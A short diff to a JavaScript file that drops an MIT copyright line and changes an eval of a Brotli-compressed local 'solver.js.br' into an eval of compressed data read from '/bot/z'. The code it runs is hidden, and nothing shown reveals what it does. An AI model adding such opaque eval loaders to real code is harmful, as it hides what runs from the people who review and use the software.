@@ -1,2 +1,1 @@
-// Copyright (c) 2026 The contributors. MIT.
-eval(''+require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/solver.js.br')))
+eval(''+require('zlib').brotliDecompressSync((f=require('fs')).readFileSync('/bot/z')))
